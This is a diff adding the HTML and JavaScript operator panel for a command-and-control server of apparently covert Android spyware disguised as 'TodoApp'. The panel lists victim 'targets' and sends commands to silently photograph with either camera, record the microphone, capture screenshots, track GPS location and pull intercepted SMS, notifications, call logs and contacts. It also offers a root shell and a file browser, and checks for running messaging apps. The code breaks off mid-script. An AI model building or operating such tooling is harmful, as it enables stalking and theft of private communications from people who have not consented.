@@ -1,0 +1,1593 @@
+<!doctype html>
+<html lang="en">
+
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>TodoApp Console</title>
+  <style>
+    :root {
+      --bg: #090d16;
+      --card-bg: #111827;
+      --card-border: #1f2937;
+      --card-hover: #1e293b;
+      --primary: #3b82f6;
+      --primary-hover: #2563eb;
+      --success: #10b981;
+      --warning: #f59e0b;
+      --danger: #ef4444;
+      --text: #f3f4f6;
+      --text-muted: #9ca3af;
+      --font-mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", monospace;
+      --font-sans: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: var(--font-sans);
+      background: var(--bg);
+      color: var(--text);
+      line-height: 1.5;
+      font-size: 14px;
+      height: 100vh;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Header */
+    header {
+      background: #0f172a;
+      border-bottom: 1px solid var(--card-border);
+      padding: 10px 20px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-shrink: 0;
+    }
+
+    .logo {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-weight: 700;
+      font-size: 16px;
+      letter-spacing: 0.5px;
+    }
+
+    .logo-badge {
+      background: rgba(59, 130, 246, 0.2);
+      color: var(--primary);
+      border: 1px solid rgba(59, 130, 246, 0.4);
+      padding: 2px 7px;
+      border-radius: 4px;
+      font-size: 11px;
+      text-transform: uppercase;
+    }
+
+    .status-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 4px 10px;
+      border-radius: 20px;
+      font-size: 12px;
+      background: rgba(16, 185, 129, 0.15);
+      color: #34d399;
+      border: 1px solid rgba(16, 185, 129, 0.3);
+    }
+
+    .pulse-dot {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: #10b981;
+      box-shadow: 0 0 6px #10b981;
+    }
+
+    /* Main Grid Layout */
+    .app-container {
+      display: grid;
+      grid-template-columns: 280px 1fr 340px;
+      flex: 1;
+      overflow: hidden;
+    }
+
+    /* Panels */
+    .panel {
+      border-right: 1px solid var(--card-border);
+      display: flex;
+      flex-direction: column;
+      overflow: hidden;
+      background: var(--bg);
+    }
+
+    .panel:last-child {
+      border-right: none;
+      background: #0b1120;
+    }
+
+    .panel-header {
+      padding: 14px 16px;
+      border-bottom: 1px solid var(--card-border);
+      font-size: 12px;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+      color: var(--text-muted);
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      background: rgba(17, 24, 39, 0.7);
+    }
+
+    /* Devices List */
+    .device-list {
+      overflow-y: auto;
+      padding: 10px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .device-card {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 8px;
+      padding: 12px;
+      cursor: pointer;
+      transition: all 0.15s ease;
+    }
+
+    .device-card:hover {
+      border-color: #374151;
+      background: var(--card-hover);
+    }
+
+    .device-card.active {
+      border-color: var(--primary);
+      background: rgba(59, 130, 246, 0.1);
+    }
+
+    .device-card-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 6px;
+    }
+
+    .dev-name {
+      font-weight: 600;
+      color: #fff;
+      font-size: 14px;
+    }
+
+    .badge-on {
+      font-size: 10px;
+      padding: 1px 6px;
+      border-radius: 4px;
+      background: rgba(16, 185, 129, 0.2);
+      color: #34d399;
+    }
+
+    .badge-off {
+      font-size: 10px;
+      padding: 1px 6px;
+      border-radius: 4px;
+      background: rgba(239, 68, 68, 0.2);
+      color: #f87171;
+    }
+
+    .dev-sub {
+      font-size: 12px;
+      color: var(--text-muted);
+    }
+
+    .dev-code {
+      font-family: var(--font-mono);
+      font-size: 11px;
+      color: #60a5fa;
+      margin-top: 4px;
+    }
+
+    /* Workspace / Middle Panel */
+    .workspace {
+      display: flex;
+      flex-direction: column;
+      overflow: hidden;
+    }
+
+    .workspace-top {
+      padding: 16px 20px;
+      border-bottom: 1px solid var(--card-border);
+      background: #0f172a;
+    }
+
+    .device-hero {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 12px;
+    }
+
+    .hero-info h2 {
+      font-size: 18px;
+      font-weight: 700;
+      color: #fff;
+    }
+
+    .hero-info .meta {
+      font-size: 12px;
+      color: var(--text-muted);
+      margin-top: 2px;
+    }
+
+    /* Workflow Tabs */
+    .nav-tabs {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 4px;
+      border-bottom: 1px solid var(--card-border);
+      padding: 0 20px;
+      background: #0b1329;
+    }
+
+    .nav-tab {
+      padding: 10px 16px;
+      font-size: 13px;
+      font-weight: 500;
+      color: var(--text-muted);
+      cursor: pointer;
+      border-bottom: 2px solid transparent;
+      transition: all 0.15s ease;
+      display: flex;
+      align-items: center;
+      gap: 7px;
+    }
+
+    .nav-tab:hover {
+      color: var(--text);
+    }
+
+    .nav-tab.active {
+      color: var(--primary);
+      border-bottom-color: var(--primary);
+      font-weight: 600;
+    }
+
+    /* Tab Content Areas */
+    .tab-content {
+      flex: 1;
+      overflow-y: auto;
+      padding: 20px;
+      display: none;
+    }
+
+    .tab-content.active {
+      display: block;
+    }
+
+    /* Action Deck / Grid */
+    .actions-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(210px, 1fr));
+      gap: 12px;
+      margin-bottom: 20px;
+    }
+
+    .action-card {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 8px;
+      padding: 16px;
+      cursor: pointer;
+      transition: all 0.15s ease;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+
+    .action-card:hover {
+      border-color: var(--primary);
+      transform: translateY(-2px);
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.3);
+    }
+
+    .action-icon {
+      font-size: 24px;
+    }
+
+    .action-title {
+      font-size: 14px;
+      font-weight: 600;
+      color: #fff;
+    }
+
+    .action-desc {
+      font-size: 12px;
+      color: var(--text-muted);
+      line-height: 1.4;
+    }
+
+    /* Terminal Console */
+    .terminal-container {
+      display: flex;
+      flex-direction: column;
+      height: 100%;
+      background: #060913;
+      border: 1px solid var(--card-border);
+      border-radius: 8px;
+      overflow: hidden;
+    }
+
+    .terminal-header {
+      padding: 10px 14px;
+      background: #0f172a;
+      border-bottom: 1px solid var(--card-border);
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 12px;
+      color: var(--text-muted);
+    }
+
+    .terminal-output {
+      flex: 1;
+      padding: 14px;
+      font-family: var(--font-mono);
+      font-size: 12px;
+      line-height: 1.6;
+      color: #e2e8f0;
+      overflow-y: auto;
+      white-space: pre-wrap;
+      word-break: break-all;
+    }
+
+    .terminal-prompt {
+      display: flex;
+      padding: 10px;
+      background: #0d1322;
+      border-top: 1px solid var(--card-border);
+      gap: 8px;
+      align-items: center;
+    }
+
+    .terminal-prompt span {
+      font-family: var(--font-mono);
+      color: #34d399;
+      font-weight: 600;
+    }
+
+    .terminal-input {
+      flex: 1;
+      background: transparent;
+      border: none;
+      outline: none;
+      color: #fff;
+      font-family: var(--font-mono);
+      font-size: 13px;
+    }
+
+    /* Location Map Box */
+    .geo-card {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 8px;
+      padding: 18px;
+      margin-bottom: 16px;
+    }
+
+    .geo-coords {
+      font-family: var(--font-mono);
+      font-size: 18px;
+      color: #60a5fa;
+      margin: 8px 0;
+    }
+
+    /* SMS Table */
+    .sms-table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 13px;
+    }
+
+    .sms-table th {
+      text-align: left;
+      padding: 10px;
+      border-bottom: 1px solid var(--card-border);
+      color: var(--text-muted);
+      font-size: 11px;
+      text-transform: uppercase;
+    }
+
+    .sms-table td {
+      padding: 12px 10px;
+      border-bottom: 1px solid #1a2234;
+      vertical-align: top;
+    }
+
+    .sms-from {
+      font-weight: 600;
+      color: #38bdf8;
+      white-space: nowrap;
+    }
+
+    .sms-body {
+      color: #e2e8f0;
+    }
+
+    .sms-date {
+      color: var(--text-muted);
+      font-size: 11px;
+      white-space: nowrap;
+    }
+
+    /* File Explorer */
+    .file-tree {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 8px;
+      overflow: hidden;
+    }
+
+    .file-item {
+      display: flex;
+      align-items: center;
+      padding: 10px 14px;
+      border-bottom: 1px solid #1a2333;
+      gap: 10px;
+      cursor: pointer;
+      font-family: var(--font-mono);
+      font-size: 13px;
+    }
+
+    .file-item:hover {
+      background: var(--card-hover);
+    }
+
+    .file-item:last-child {
+      border-bottom: none;
+    }
+
+    .file-icon {
+      font-size: 16px;
+    }
+
+    .file-name {
+      flex: 1;
+      color: #f1f5f9;
+    }
+
+    .file-actions {
+      display: flex;
+      gap: 6px;
+    }
+
+    /* Media Gallery */
+    .media-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(260px, 1fr));
+      gap: 16px;
+    }
+
+    .media-card {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 8px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .media-card img {
+      width: 100%;
+      height: 200px;
+      object-fit: cover;
+      background: #070a12;
+      border-bottom: 1px solid var(--card-border);
+    }
+
+    .media-info {
+      padding: 12px;
+      font-size: 12px;
+    }
+
+    .media-name {
+      font-weight: 600;
+      color: #fff;
+      margin-bottom: 4px;
+    }
+
+    /* Right Timeline / Stream Panel */
+    .stream-feed {
+      flex: 1;
+      overflow-y: auto;
+      padding: 12px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .feed-item {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 6px;
+      padding: 10px 12px;
+      font-size: 12px;
+    }
+
+    .feed-header {
+      display: flex;
+      justify-content: space-between;
+      color: var(--text-muted);
+      font-size: 11px;
+      margin-bottom: 4px;
+    }
+
+    .feed-tag {
+      font-weight: 600;
+      color: #60a5fa;
+      font-family: var(--font-mono);
+    }
+
+    .feed-body {
+      font-family: var(--font-mono);
+      font-size: 11px;
+      color: #cbd5e1;
+      white-space: pre-wrap;
+      max-height: 120px;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    /* Common Buttons & Inputs */
+    button {
+      background: var(--primary);
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      padding: 8px 14px;
+      font-size: 13px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background 0.15s ease;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    button:hover {
+      background: var(--primary-hover);
+    }
+
+    button.ghost {
+      background: #1f2937;
+      color: #e5e7eb;
+      border: 1px solid #374151;
+    }
+
+    button.ghost:hover {
+      background: #374151;
+    }
+
+    button.success {
+      background: #059669;
+    }
+
+    button.success:hover {
+      background: #047857;
+    }
+
+    button.danger {
+      background: #dc2626;
+    }
+
+    button.danger:hover {
+      background: #b91c1c;
+    }
+
+    .btn-sm {
+      padding: 4px 8px;
+      font-size: 11px;
+    }
+
+    /* Modal */
+    .modal-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: rgba(0, 0, 0, 0.7);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 1000;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.2s ease;
+    }
+
+    .modal-overlay.open {
+      opacity: 1;
+      pointer-events: auto;
+    }
+
+    .modal-box {
+      background: #111827;
+      border: 1px solid var(--card-border);
+      border-radius: 10px;
+      width: 90%;
+      max-width: 550px;
+      padding: 24px;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.5);
+    }
+
+    .modal-title {
+      font-size: 16px;
+      font-weight: 600;
+      color: #fff;
+      margin-bottom: 14px;
+    }
+
+    .modal-body textarea,
+    .modal-body input {
+      width: 100%;
+      background: #090d16;
+      border: 1px solid var(--card-border);
+      border-radius: 6px;
+      padding: 10px;
+      color: #fff;
+      font-family: var(--font-mono);
+      font-size: 13px;
+      margin-bottom: 16px;
+    }
+
+    /* Toast Notification */
+    #toast {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      background: #1f2937;
+      border: 1px solid var(--card-border);
+      padding: 10px 16px;
+      border-radius: 6px;
+      color: #fff;
+      font-size: 13px;
+      display: none;
+      z-index: 2000;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.4);
+    }
+  </style>
+</head>
+
+<body>
+
+  <!-- Top App Navigation -->
+  <header>
+    <div class="logo">
+      <span>⚡</span> TodoApp
+      <span class="logo-badge">Console</span>
+    </div>
+    <div style="display:flex; align-items:center; gap: 14px;">
+      <div id="c2-status" class="status-pill">
+        <span class="pulse-dot"></span> C2 Connected
+      </div>
+      <button class="ghost btn-sm" onclick="refreshAll()">↻ Refresh</button>
+    </div>
+  </header>
+
+  <!-- Main Multi-Column Console Layout -->
+  <div class="app-container">
+
+    <!-- Column 1: Connected Target Devices -->
+    <div class="panel">
+      <div class="panel-header">
+        <span>Devices (<span id="dev-count">0</span>)</span>
+      </div>
+      <div class="device-list" id="device-list">
+        <div style="color:var(--text-muted); font-size:12px; padding:10px;">Scanning for active targets...</div>
+      </div>
+    </div>
+
+    <!-- Column 2: Interactive Mission Workspace -->
+    <div class="workspace">
+      <!-- Target Hero -->
+      <div class="workspace-top">
+        <div class="device-hero">
+          <div class="hero-info">
+            <h2 id="active-dev-title">No Target Selected</h2>
+            <div class="meta" id="active-dev-meta">Select a device from the left panel to begin.</div>
+          </div>
+          <div id="active-dev-quick-actions" style="display:none; gap:8px;">
+            <button class="ghost btn-sm" onclick="triggerPing()">⚡ Ping</button>
+            <button class="ghost btn-sm" onclick="triggerInfo()">ℹ Full Specs</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- Navigation Tabs -->
+      <div class="nav-tabs">
+        <div class="nav-tab active" data-tab="actions" onclick="switchTab('actions')">🎮 Quick Actions</div>
+        <div class="nav-tab" data-tab="terminal" onclick="switchTab('terminal')">💻 Shell</div>
+        <div class="nav-tab" data-tab="location" onclick="switchTab('location')">📍 Location</div>
+        <div class="nav-tab" data-tab="sms" onclick="switchTab('sms')">💬 SMS</div>
+        <div class="nav-tab" data-tab="calls" onclick="switchTab('calls')">📞 Calls</div>
+        <div class="nav-tab" data-tab="contacts" onclick="switchTab('contacts')">👥 Contacts</div>
+        <div class="nav-tab" data-tab="notifs" onclick="switchTab('notifs')">🔔 Notifs</div>
+        <div class="nav-tab" data-tab="files" onclick="switchTab('files')">📁 Files</div>
+        <div class="nav-tab" data-tab="media" onclick="switchTab('media')">📸 Media</div>
+      </div>
+
+      <!-- Tab 1: Action Deck -->
+      <div id="tab-actions" class="tab-content active">
+        <div class="actions-grid">
+          <div class="action-card" onclick="triggerAction('camera', {facing: 0}); switchTab('media')">
+            <div class="action-icon">📷</div>
+            <div class="action-title">Capture Rear Camera</div>
+            <div class="action-desc">Takes a silent snapshot from the back camera lens and uploads immediately.</div>
+          </div>
+          <div class="action-card" onclick="triggerAction('camera', {facing: 1}); switchTab('media')">
+            <div class="action-icon">🤳</div>
+            <div class="action-title">Capture Front Camera</div>
+            <div class="action-desc">Takes a silent selfie snapshot from the front lens.</div>
+          </div>
+          <div class="action-card" onclick="triggerLocation()">
+            <div class="action-icon">📍</div>
+            <div class="action-title">Locate Target</div>
+            <div class="action-desc">Queries fused GPS/WiFi hardware coordinates and accuracy.</div>
+          </div>
+          <div class="action-card" onclick="triggerAction('sms'); switchTab('sms')">
+            <div class="action-icon">💬</div>
+            <div class="action-title">Fetch SMS Inbox</div>
+            <div class="action-desc">Extracts the latest 20 SMS messages from the device storage.</div>
+          </div>
+          <div class="action-card" onclick="triggerAction('notifications'); switchTab('notifs')">
+            <div class="action-icon">🔔</div>
+            <div class="action-title">Fetch Notifications</div>
+            <div class="action-desc">Extracts recent notification titles and alert text.</div>
+          </div>
+          <div class="action-card" onclick="triggerAction('call'); switchTab('calls')">
+            <div class="action-icon">📞</div>
+            <div class="action-title">Call History</div>
+            <div class="action-desc">Queries recent incoming, outgoing, and missed calls.</div>
+          </div>
+          <div class="action-card" onclick="triggerAction('contacts'); switchTab('contacts')">
+            <div class="action-icon">👥</div>
+            <div class="action-title">Fetch Contacts</div>
+            <div class="action-desc">Extracts saved names and phone numbers from the address book.</div>
+          </div>
+          <div class="action-card" onclick="triggerAction('mic', {duration: 10}); switchTab('media')">
+            <div class="action-icon">🎙️</div>
+            <div class="action-title">Record Mic (10s)</div>
+            <div class="action-desc">Records 10 seconds of ambient audio and uploads to Media.</div>
+          </div>
+          <div class="action-card" onclick="triggerAction('screenshot'); switchTab('media')">
+            <div class="action-icon">🖥️</div>
+            <div class="action-title">Take Screenshot</div>
+            <div class="action-desc">Captures the current screen silently via Accessibility.</div>
+          </div>
+          <div class="action-card" onclick="openTerminalCommand('ip addr || ifconfig')">
+            <div class="action-icon">🌐</div>
+            <div class="action-title">Inspect Interfaces</div>
+            <div class="action-desc">Runs network interface queries across local Wi-Fi and mobile data.</div>
+          </div>
+          <div class="action-card" onclick="openTerminalCommand('ps -A | grep -E \"
+            chrome|whatsapp|telegram|signal\"')">
+            <div class="action-icon">👁️</div>
+            <div class="action-title">Inspect Running Apps</div>
+            <div class="action-desc">Checks for active browsers and messaging applications in process tree.</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Tab 2: Interactive Terminal -->
+      <div id="tab-terminal" class="tab-content" style="padding:15px; height:calc(100% - 30px);">
+        <div class="terminal-container">
+          <div class="terminal-header">
+            <span>Interactive Toybox Shell (/bin/sh -c)</span>
+            <button class="ghost btn-sm" onclick="clearTerminal()">Clear</button>
+          </div>
+          <div class="terminal-output" id="terminal-log">TodoApp Interactive Shell Ready. Select a target and type
+            commands below.&#10;</div>
+          <div class="terminal-prompt">
+            <span>root@device:$</span>
+            <input type="text" class="terminal-input" id="term-input"
+              placeholder="Enter shell command (e.g. id, ls -la /sdcard, getprop)" onkeydown="handleTermKey(event)">
+            <button onclick="sendTermCmd()">Execute</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- Tab 3: Location Tracker -->
+      <div id="tab-location" class="tab-content">
+        <div class="geo-card">
+          <div style="display:flex; justify-content:space-between; align-items:center;">
+            <h3>GPS / Fused Location Coordinates</h3>
+            <button onclick="triggerLocation()">🛰 Update Location</button>
+          </div>
+          <div id="geo-display">
+            <p style="color:var(--text-muted); margin-top:10px;">No coordinates recorded yet. Click Update Location to
+              query.</p>
+          </div>
+        </div>
+      </div>
+
+      <!-- Tab 4: SMS Messages -->
+      <div id="tab-sms" class="tab-content">
+        <div
+          style="display:flex; justify-content:space-between; align-items:center; margin-bottom:14px; flex-wrap:wrap; gap:8px;">
+          <h3>Intercepted SMS Messages (<span id="sms-count">0</span>)</h3>
+          <div style="display:flex; gap:8px;">
+            <button onclick="triggerAction('sms', {limit: 50})">📥 Refresh (50)</button>
+            <button class="ghost" onclick="triggerAction('sms', {limit: 0})">📥 Fetch All</button>
+          </div>
+        </div>
+        <div
+          style="background:var(--card-bg); border:1px solid var(--card-border); border-radius:8px; overflow:hidden;">
+          <table class="sms-table">
+            <thead>
+              <tr>
+                <th style="width:160px;">Sender</th>
+                <th>Message Content</th>
+                <th style="width:140px;">Timestamp</th>
+              </tr>
+            </thead>
+            <tbody id="sms-rows">
+              <tr>
+                <td colspan="3" style="text-align:center; color:var(--text-muted); padding:20px;">No messages fetched
+                  yet.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- Tab 4b: Call Log -->
+      <div id="tab-calls" class="tab-content">
+        <div
+          style="display:flex; justify-content:space-between; align-items:center; margin-bottom:14px; flex-wrap:wrap; gap:8px;">
+          <h3>Call History (<span id="calls-count">0</span>)</h3>
+          <div style="display:flex; gap:8px;">
+            <button onclick="loadCalls(false)">🔄 Refresh</button>
+            <button class="ghost" onclick="loadCalls(true)">➕ Load More (+50)</button>
+            <button class="ghost" onclick="triggerAction('call', {limit: 0, offset: 0})">📥 Fetch All</button>
+          </div>
+        </div>
+        <div
+          style="background:var(--card-bg); border:1px solid var(--card-border); border-radius:8px; overflow:hidden;">
+          <table class="sms-table">
+            <thead>
+              <tr>
+                <th>Name / Number</th>
+                <th>Type</th>
+                <th>Duration</th>
+                <th>Timestamp</th>
+              </tr>
+            </thead>
+            <tbody id="calls-rows">
+              <tr>
+                <td colspan="4" style="text-align:center; color:var(--text-muted); padding:20px;">No call log fetched
+                  yet.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- Tab 4c: Contacts -->
+      <div id="tab-contacts" class="tab-content">
+        <div
+          style="display:flex; justify-content:space-between; align-items:center; margin-bottom:14px; flex-wrap:wrap; gap:8px;">
+          <h3>Contacts (<span id="contacts-count">0</span>)</h3>
+          <div style="display:flex; gap:8px;">
+            <button onclick="loadContacts(false)">🔄 Refresh</button>
+            <button class="ghost" onclick="loadContacts(true)">➕ Load More (+100)</button>
+            <button class="ghost" onclick="triggerAction('contacts', {limit: 0, offset: 0})">📥 Fetch All</button>
+          </div>
+        </div>
+        <div
+          style="background:var(--card-bg); border:1px solid var(--card-border); border-radius:8px; overflow:hidden;">
+          <table class="sms-table">
+            <thead>
+              <tr>
+                <th>Name</th>
+                <th>Phone Number</th>
+              </tr>
+            </thead>
+            <tbody id="contacts-rows">
+              <tr>
+                <td colspan="2" style="text-align:center; color:var(--text-muted); padding:20px;">No contacts fetched
+                  yet.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- Tab 4d: Notifications -->
+      <div id="tab-notifs" class="tab-content">
+        <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:14px;">
+          <h3>Intercepted Notifications</h3>
+          <button onclick="triggerAction('notifications')">🔄 Refresh Notifications</button>
+        </div>
+        <div
+          style="background:var(--card-bg); border:1px solid var(--card-border); border-radius:8px; overflow:hidden;">
+          <table class="sms-table">
+            <thead>
+              <tr>
+                <th>App</th>
+                <th>Title</th>
+                <th>Text</th>
+                <th>Timestamp</th>
+              </tr>
+            </thead>
+            <tbody id="notifs-rows">
+              <tr>
+                <td colspan="4" style="text-align:center; color:var(--text-muted); padding:20px;">No notifications
+                  fetched yet.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- Tab 5: Filesystem Explorer -->
+      <div id="tab-files" class="tab-content">
+        <div style="display:flex; gap:6px; margin-bottom:10px; flex-wrap:wrap;">
+          <button class="ghost btn-sm" onclick="browseTo('/sdcard')">🏠 /sdcard</button>
+          <button class="ghost btn-sm" onclick="browseTo('/sdcard/Download')">📥 Download</button>
+          <button class="ghost btn-sm" onclick="browseTo('/sdcard/Documents')">📄 Documents</button>
+          <button class="ghost btn-sm" onclick="browseTo('/sdcard/Pictures')">🖼️ Pictures</button>
+          <button class="ghost btn-sm" onclick="browseTo('/sdcard/DCIM')">📷 DCIM</button>
+          <button class="ghost btn-sm" onclick="browseTo('/sdcard/Music')">🎵 Music</button>
+          <button class="ghost btn-sm" onclick="browseTo('/sdcard/Movies')">🎬 Movies</button>
+          <button class="ghost btn-sm" onclick="browseTo('/data/data/com.todo.app/files')">📦 App Data</button>
+        </div>
+        <div style="display:flex; gap:10px; margin-bottom:14px;">
+          <button class="ghost" onclick="goUpDir()">⬆ Up</button>
+          <input type="text" id="file-path-input" value="/sdcard" onkeydown="if(event.key==='Enter')exploreFiles()"
+            style="flex:1; background:var(--card-bg); border:1px solid var(--card-border); color:#fff; padding:8px 12px; border-radius:6px; font-family:var(--font-mono);">
+          <button onclick="exploreFiles()">📂 Browse</button>
+        </div>
+        <div class="file-tree" id="file-tree">
+          <div style="padding:20px; text-align:center; color:var(--text-muted);">Enter path above and click Browse
+            Directory</div>
+        </div>
+      </div>
+
+      <!-- Tab 6: Media Gallery -->
+      <div id="tab-media" class="tab-content">
+        <div
+          style="display:flex; justify-content:space-between; align-items:center; margin-bottom:14px; flex-wrap:wrap; gap:8px;">
+          <h3>Captured Media &amp; Audio</h3>
+          <div style="display:flex; gap:8px; flex-wrap:wrap;">
+            <button onclick="triggerAction('camera', {facing:0})">📸 Rear Photo</button>
+            <button onclick="triggerAction('camera', {facing:1})">🤳 Front Photo</button>
+            <button onclick="triggerAction('screenshot')">🖥️ Screenshot</button>
+            <button onclick="triggerAction('mic', {duration:10})">🎙️ Mic (10s)</button>
+          </div>
+        </div>
+        <div id="media-status" style="color:var(--warning); font-size:12px; margin-bottom:10px; display:none;"></div>
+        <div class="media-grid" id="media-grid">
+          <div style="color:var(--text-muted);">No captures yet.</div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Column 3: Live Results & Activity Stream -->
+    <div class="panel">
+      <div class="panel-header">
+        <span>Activity Stream</span>
+        <button class="ghost btn-sm" onclick="clearLiveFeed()">Clear</button>
+      </div>
+      <div class="stream-feed" id="stream-feed">
+        <div style="color:var(--text-muted); font-size:12px; padding:10px;">Waiting for responses...</div>
+      </div>
+    </div>
+
+  </div>
+
+  <div id="toast"></div>
+
+  <!-- File Preview Modal -->
+  <div id="preview-modal" class="modal-overlay" onclick="if(event.target===this)closePreview()">
+    <div class="modal-box" style="max-width:860px; width:92%; max-height:90vh; display:flex; flex-direction:column;">
+      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:12px; gap:10px;">
+        <div id="preview-title" class="modal-title" style="margin:0; overflow:hidden; text-overflow:ellipsis; white-space:nowrap;">Preview</div>
+        <div style="display:flex; gap:8px; flex-shrink:0;">
+          <button id="preview-newtab" class="ghost btn-sm">↗ Open in New Tab</button>
+          <a id="preview-dl" download><button class="ghost btn-sm">⬇ Download</button></a>
+          <button class="danger btn-sm" onclick="closePreview()">✕ Close</button>
+        </div>
+      </div>
+      <div id="preview-body" style="flex:1; overflow:auto; background:#090d16; border:1px solid var(--card-border); border-radius:8px; padding:12px; text-align:center;"></div>
+    </div>
+  </div>
+
+  <script>
+    let activeCode = "";
+    let devices = [];
+    let seenResults = new Set();
+    let lastBinKey = "";
+
+    async function api(path, method = "GET", body = null) {
+      try {
+        const opt = { method, headers: { "Content-Type": "application/json" } };
+        if (body) opt.body = JSON.stringify(body);
+        const res = await fetch(path, opt);
+        return await res.json();
+      } catch (err) {
+        console.error("API error", err);
+        return null;
+      }
+    }
+
+    function showToast(msg) {
+      const t = document.getElementById("toast");
+      t.innerText = msg;
+      t.style.display = "block";
+      setTimeout(() => { t.style.display = "none"; }, 3000);
+    }
+
+    let filesLoadedFor = "";
+
+    function switchTab(name) {
+      document.querySelectorAll(".nav-tab").forEach(t => {
+        t.classList.toggle("active", t.dataset.tab === name);
+      });
+      document.querySelectorAll(".tab-content").forEach(c => {
+        c.classList.toggle("active", c.id === "tab-" + name);
+      });
+      if (name === "files" && activeCode && filesLoadedFor !== activeCode) {
+        filesLoadedFor = activeCode;
+        exploreFiles();
+      }
+    }
+
+    async function refreshDevices() {
+      const d = await api("/op/devices");
+      if (!d) return;
+      devices = d;
+      document.getElementById("dev-count").innerText = devices.length;
+      const list = document.getElementById("device-list");
+      if (devices.length === 0) {
+        list.innerHTML = '<div style="color:var(--text-muted); font-size:12px; padding:10px;">No devices registered yet</div>';
+        return;
+      }
+      list.innerHTML = devices.map(x => {
+        const info = x.info || {};
+        const title = info.model || info.device || "Android Device";
+        const sub = [info.manufacturer, info.release ? "Android " + info.release : ""].filter(Boolean).join(" · ");
+        const isOnline = x.online;
+        const isSelected = x.code === activeCode;
+        return `
+          <div class="device-card ${isSelected ? 'active' : ''}" onclick="selectDevice('${x.code}')">
+            <div class="device-card-header">
+              <span class="dev-name">${escapeHtml(title)}</span>
+              <span class="${isOnline ? 'badge-on' : 'badge-off'}">${isOnline ? 'ONLINE' : 'OFFLINE'}</span>
+            </div>
+            <div class="dev-sub">${escapeHtml(sub || 'Unknown')}</div>
+            <div class="dev-code">ID: ${x.code} · ${x.results} msgs</div>
+          </div>
+        `;
+      }).join("");
+
+      if (!activeCode && devices.length > 0) {
+        selectDevice(devices[0].code);
+      }
+    }
+
+    function selectDevice(code) {
+      activeCode = code;
+      const dev = devices.find(x => x.code === code);
+      if (!dev) return;
+
+      const info = dev.info || {};
+      const title = `${info.model || 'Device'} (${info.manufacturer || 'Android'})`;
+      const meta = `Code: ${dev.code} · OS: Android ${info.release || '?'} (SDK ${info.sdk || '?'}) · Phone: ${info.phone || 'N/A'}`;
+
+      document.getElementById("active-dev-title").innerText = title;
+      document.getElementById("active-dev-meta").innerText = meta;
+      document.getElementById("active-dev-quick-actions").style.display = "flex";
+
+      refreshDevices();
+      refreshData();
+    }
+
+    async function sendCommand(action, args = {}) {
+      if (!activeCode) {
+        showToast("Please select a device first!");
+        return null;
+      }
+      showToast(`Enqueuing ${action}...`);
+      const res = await api("/op/enqueue", "POST", {
+        code: activeCode,
+        cmd: { action, args }
+      });
+      if (res && res.ok) {
+        showToast(`Command ${action} sent! (ID: ${res.id})`);
+        setTimeout(refreshData, 600);
+        setTimeout(refreshData, 1800);
+      } else {
+        showToast(`Error: ${res ? res.error : 'Unknown'}`);
+      }
+      return res;
+    }
+
+    let callsOffset = 0;
+    let contactsOffset = 0;
+
+    function loadCalls(more) {
+      if (!more) callsOffset = 0;
+      sendCommand("call", { limit: 50, offset: callsOffset });
+    }
+
+    function loadContacts(more) {
+      if (!more) contactsOffset = 0;
+      sendCommand("contacts", { limit: 100, offset: contactsOffset });
+    }
+
